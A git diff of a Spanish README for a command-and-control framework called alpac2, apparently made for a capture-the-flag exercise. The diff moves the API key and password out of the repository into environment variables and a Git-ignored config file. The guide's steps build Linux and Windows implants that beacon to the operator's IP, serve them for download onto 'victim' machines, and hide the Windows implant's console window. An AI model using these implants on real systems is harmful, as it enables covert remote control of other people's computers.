@@ -57,14 +57,16 @@ cd /opt/alpac2/dist && python3 -m http.server 9090
 ```
 
 ### Compilar implants (desde Ubuntu, reemplaza IP)
+
+Define `C2_KEY` en tu entorno local con la misma API key de `config.json`; los scripts ya no incluyen una clave predeterminada.
 ```bash
 # Linux
 cd /opt/alpac2/implants/linux
-C2_URL=http://TU_IP:8080 bash build.sh
+C2_URL=http://TU_IP:8080 C2_KEY="$C2_KEY" bash build.sh
 
 # Windows
 cd /opt/alpac2/implants/windows
-C2_URL=http://TU_IP:8080 bash build.sh
+C2_URL=http://TU_IP:8080 C2_KEY="$C2_KEY" bash build.sh
 ```
 
 ### Víctima Linux
@@ -89,14 +91,20 @@ C:\Users\Public\implant.exe
 
 ## PASO 1 — Configurar `config.json`
 
-Edita el archivo `config.json` en la raíz del proyecto **una sola vez**:
+Copia la plantilla y edita tu configuración local **una sola vez**:
+
+```bash
+cp config.example.json config.json
+```
+
+`config.json` está excluido de Git. No subas tu IP real ni tus credenciales. Genera una API key y una contraseña propias; los valores siguientes son marcadores:
 
 ```json
 {
   "public_ip": "203.0.113.42",
   "port": 8080,
-  "api_key": "CTF_API_KEY_2024",
-  "admin_password": "mi_password_seguro"
+  "api_key": "CHANGE_THIS_API_KEY",
+  "admin_password": "CHANGE_THIS_PASSWORD"
 }
 ```
 
@@ -176,16 +184,16 @@ go version
 cd alpac2/implants/linux
 
 # Compilar con tu IP pública bakeada dentro del binario
-C2_URL=http://203.0.113.42:8080 bash build.sh
+C2_URL=http://203.0.113.42:8080 C2_KEY="$C2_KEY" bash build.sh
 
 # El script produce:
 #   ../../dist/implant_linux_amd64   ← para x86_64 (la mayoría de sistemas)
 #   ../../dist/implant_linux_arm64   ← para ARM (Raspberry Pi, etc.)
 ```
 
-Para cambiar también la API key (recomendado):
+La API key es obligatoria y se pasa por `C2_KEY`:
 ```bash
-C2_URL=http://203.0.113.42:8080 C2_KEY=mi_clave_secreta bash build.sh
+C2_URL=http://203.0.113.42:8080 C2_KEY="$C2_KEY" bash build.sh
 ```
 
 > **¿Cuándo recompilar?**
@@ -202,7 +210,7 @@ Go hace cross-compile nativo con `CGO_ENABLED=0`.
 cd /opt/alpac2/implants/windows
 
 # Compilar con tu IP pública bakeada
-C2_URL=http://203.0.113.42:8080 bash build.sh
+C2_URL=http://203.0.113.42:8080 C2_KEY="$C2_KEY" bash build.sh
 
 # Produce:
 #   ../../dist/implant_windows_amd64.exe   ← Windows 64-bit (la mayoría)
@@ -211,7 +219,7 @@ C2_URL=http://203.0.113.42:8080 bash build.sh
 
 Con API key personalizada:
 ```bash
-C2_URL=http://203.0.113.42:8080 C2_KEY=mi_clave_secreta bash build.sh
+C2_URL=http://203.0.113.42:8080 C2_KEY="$C2_KEY" bash build.sh
 ```
 
 > El `.exe` usa `-H windowsgui` → **no aparece ninguna ventana de consola** al ejecutarse.
